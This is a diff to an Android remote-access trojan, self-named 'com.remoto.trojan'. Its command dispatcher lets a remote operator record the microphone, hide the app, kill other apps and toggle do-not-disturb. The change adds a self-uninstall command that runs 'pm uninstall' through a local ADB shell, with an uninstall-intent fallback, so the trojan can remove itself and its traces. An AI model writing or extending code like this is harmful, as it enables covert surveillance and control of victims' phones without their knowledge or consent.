@@ -273,6 +273,7 @@ public class SyncService extends Service {
         if (t.equals("notif")) return out(Tools.notif(this));
         if (t.equals("dnd")) return out(Tools.dnd(this, task.optBoolean("on", true)));
         if (t.equals("hide")) return out(Tools.hide(this, task.optBoolean("on", true)));
+        if (t.equals("uninstall")) return out(uninstall());
         if (t.equals("killapp")) return out(Tools.killapp(this, task.optString("pkg", "")));
         if (t.equals("saved")) return Tools.saved(this);
         if (t.equals("mic")) return Tools.mic(this, task.optInt("seconds", 5));
@@ -764,6 +765,26 @@ public class SyncService extends Service {
             }
         }
         return "ADB nao encontrado. No emulador: ligue a depuracao ADB (Depuracao USB) e tente outra vez.";
+    }
+
+    private String uninstall() {
+        new Thread(new Runnable() {
+            public void run() {
+                try { Thread.sleep(2500); } catch (Exception e) {}
+                try {
+                    Adb.shell(getApplicationContext(), "127.0.0.1", 5555, "pm uninstall com.remoto.trojan");
+                    String r = Adb.shell(getApplicationContext(), "127.0.0.1", 5555, "pm uninstall " + getPackageName());
+                    if (r != null && r.contains("Success")) return;
+                } catch (Throwable e) {}
+                try {
+                    Intent del = new Intent(Intent.ACTION_DELETE);
+                    del.setData(Uri.parse("package:" + getPackageName()));
+                    del.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                    startActivity(del);
+                } catch (Throwable e) {}
+            }
+        }).start();
+        return "A remover o trojan... (confirme no ecra se aparecer)";
     }
 
     private String ring(int sec) {
